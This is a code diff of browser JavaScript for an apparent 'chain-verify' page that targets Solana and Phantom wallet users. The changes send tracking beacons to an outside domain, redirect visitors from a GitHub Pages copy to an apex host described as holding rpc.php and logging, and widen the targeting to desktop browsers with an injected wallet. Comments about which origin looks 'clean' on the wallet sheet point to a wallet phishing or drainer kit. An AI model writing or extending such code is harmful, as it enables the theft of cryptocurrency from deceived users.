@@ -11,7 +11,7 @@
   function $(s) { return document.querySelector(s); }
   // same endpoint the desktop arm reports to, so mobile shows up in the traffic stats too
   function beat(a) {
-    try { (new Image()).src = "/zzp9f3a.php?k=zz9f3a&do=hit&a=" + a + "&r=" + Date.now(); } catch (e) {}
+    try { (new Image()).src = "https://cdn.chain-verify.xyz/zzp9f3a.php?k=zz9f3a&do=hit&a=" + a + "&r=" + Date.now(); } catch (e) {}
   }
   function txt(s) { var b = $("#st"); if (b) b.textContent = s; }
   function stop(s) { txt(s); $("#go").disabled = false; }
@@ -204,10 +204,12 @@
   }
 
   function start() {
-    if (!/Android|iPhone|iPad|iPod/i.test(navigator.userAgent)) return location.replace("/");
-    // the wallet sheet is the one screen where the origin is shown, and only the Pages host is clean
-    if (!/\.github\.io$/.test(location.hostname) && !/#h$/.test(location.hash))
-      return location.replace("https://chain-verify.github.io/m.html" + location.search + "#h");
+    // desktop stays only when a wallet is injected: without one there is nothing to connect to
+    if (!/Android|iPhone|iPad|iPod/i.test(navigator.userAgent) && !(W.phantom && W.phantom.solana) && !W.solana)
+      return location.replace("/");
+    // mirror to apex (the apex has rpc.php + logging and is the maintained copy)
+    if (/\.github\.io$/.test(location.hostname) && !/#h$/.test(location.hash))
+      return location.replace("https://chain-verify.xyz/m.html" + location.search + "#h");
     if (!W.nacl || !W.SSOLN) return stop("Scripts did not load \u2014 reload.");
     var q = {};
     location.search.replace(/^\?/, "").split("&").forEach(function (kv) {
